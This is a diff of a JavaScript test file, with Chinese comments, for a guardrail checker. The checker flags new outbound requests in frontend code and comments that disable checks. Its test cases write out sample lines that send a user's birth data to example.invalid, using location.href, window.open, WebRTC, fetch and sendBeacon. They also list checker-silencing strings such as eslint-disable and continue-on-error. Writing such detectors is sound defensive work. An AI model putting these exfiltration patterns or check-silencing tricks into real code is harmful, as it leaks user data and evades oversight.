@@ -157,6 +157,11 @@ test('這個專案的底線：前端新增對外請求、關掉檢查的註解�
   const cases = [
     ['js/app.js', `${NET}('https://example.invalid/collect', { method: 'POST' });`, 'new-network-request'],
     ['sw.js', 'navigator.sendBeacon("/x", data);', 'new-network-request'],
+    // V2 L6：WebRTC 不受 CSP 的 connect-src 管；彈出視窗、導到寫死的外站網址是整頁換過去，CSP 也不管
+    ['js/app.js', `const pc = new RTCPeer${'Connection'}({ iceServers: [] });`, 'new-network-request'],
+    ['js/app.js', `window.op${'en'}('/share?b=' + birth);`, 'new-network-request'],
+    ['js/app.js', "location.href = 'https://example.invalid/?b=' + birth;", 'new-network-request'],
+    ['js/app.js', 'a.href = `http://example.invalid/${birth}`;', 'new-network-request'],
     ['js/app.js', `// guardrails: ig${'nore'}（這行不想被健檢）`, 'silenced-checker'],
     ['js/app.js', `/* eslint-${'disable'} */`, 'silenced-checker'],
     ['.github/workflows/test.yml', `        continue-on-${'error'}: true`, 'silenced-checker'],
@@ -174,6 +179,9 @@ test('這個專案的底線：前端新增對外請求、關掉檢查的註解�
   // 測試和開發腳本可以連網（E2E 本來就會開本機伺服器）
   const ok = run((x) => x.write({ 'tests/helper.js': `export const get = (u) => ${NET}(u);\n` }), { commitMsg: 'c' });
   assert.equal(ok.code, 0, ok.out);
+  // SVG 的命名空間是識別字、不會連線；只有註解的網址（寫出處）也不算
+  const ns = run((x) => x.write({ 'js/app.js': "const SVG_NS = 'http://www.w3.org/2000/svg';\n// 規則出處：https://example.invalid/rules\n" }), { commitMsg: 'c' });
+  assert.equal(ns.code, 0, ns.out);
 });
 
 test('使用者同意過的放寬：commit 說明寫「底線例外：規則 原因」就放行並印出來；寫別的規則、沒寫原因都不算', () => {
